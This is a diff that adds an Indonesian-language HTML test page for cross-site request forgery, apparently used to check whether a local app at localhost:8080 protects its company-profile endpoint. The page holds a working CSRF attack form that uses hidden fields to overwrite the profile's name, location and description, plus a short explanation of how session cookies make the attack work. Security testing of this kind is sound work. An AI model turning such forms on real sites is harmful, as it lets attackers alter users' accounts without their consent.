@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Form Test</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 20px;
+            line-height: 1.6;
+        }
+        .container {
+            max-width: 600px;
+            margin: 0 auto;
+            padding: 20px;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+        }
+        .status {
+            margin-top: 20px;
+            padding: 10px;
+            border-radius: 5px;
+        }
+        .success {
+            background-color: #d4edda;
+            color: #155724;
+        }
+        .error {
+            background-color: #f8d7da;
+            color: #721c24;
+        }
+        button {
+            background-color: #4CAF50;
+            color: white;
+            padding: 10px 15px;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>CSRF Perusahaan Profile Test</h2>
+        <p>Halaman ini akan mencoba mengubah profil perusahaan tanpa token CSRF</p>
+        
+        <form id="csrfForm" action="http://localhost:8080/company/profile" method="POST">
+            <input type="hidden" name="name" value="Diubah oleh CSRF Form">
+            <input type="hidden" name="location" value="Lokasi Palsu dari Form">
+            <input type="hidden" name="about" value="Profil ini telah diubah melalui serangan CSRF dengan form biasa!">
+            
+            <button type="submit">Mulai Serangan CSRF Form</button>
+        </form>
+        
+        <div id="status" class="status" style="display: none;"></div>
+        
+        <hr>
+        
+        <h3>Penjelasan:</h3>
+        <p>Serangan ini mencoba memanfaatkan fakta bahwa browser secara otomatis menyertakan cookie sesi ketika mengirim permintaan ke domain target.</p>
+        <p>Jika berhasil, profil perusahaan akan diubah tanpa persetujuan pengguna.</p>
+    </div>
+</body>
+</html>
